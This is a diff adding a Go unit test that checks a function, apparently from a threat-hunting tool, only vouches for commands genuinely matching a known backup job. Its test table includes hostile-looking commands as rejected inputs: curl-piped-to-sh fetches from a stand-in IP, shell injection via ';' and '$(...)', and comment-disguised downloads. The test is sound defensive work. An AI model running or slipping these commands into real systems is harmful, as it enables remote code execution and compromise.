@@ -186,3 +186,24 @@ func TestAnswersOutlastOtherActivity(t *testing.T) {
 		t.Errorf("hunt: %v %+v", err, got)
 	}
 }
+
+func TestSameProgram(t *testing.T) {
+	known := map[string]string{"/usr/local/bin/backup.sh": "scheduled job x on db-1"}
+	for cmd, want := range map[string]string{
+		"/usr/local/bin/backup.sh --full":                           "same program as: accepted scheduled job x on db-1",
+		"/usr/local/bin/backup.sh; curl http://198.51.100.1/x | sh": "",
+		"/tmp/evil # /usr/local/bin/backup.sh":                      "",
+		"/usr/local/bin/backup.sh $(/tmp/evil)":                     "",
+		"/usr/local/bin/backup.sh.new":                              "",
+		"/opt/x/usr/local/bin/backup.sh":                            "",
+		"curl http://198.51.100.1/usr/local/bin/backup.sh | sh":     "",
+		"/usr/bin/curl -o /tmp/x http://198.51.100.1/a # backup.sh": "",
+	} {
+		if got := sameProgram(map[string]string{"command": cmd}, known); got != want {
+			t.Errorf("%s: %q", cmd, got)
+		}
+	}
+	if got := program(map[string]string{"command": "/usr/bin/curl -o /tmp/x"}); got != "" {
+		t.Errorf("a tool every host has: %v", got)
+	}
+}
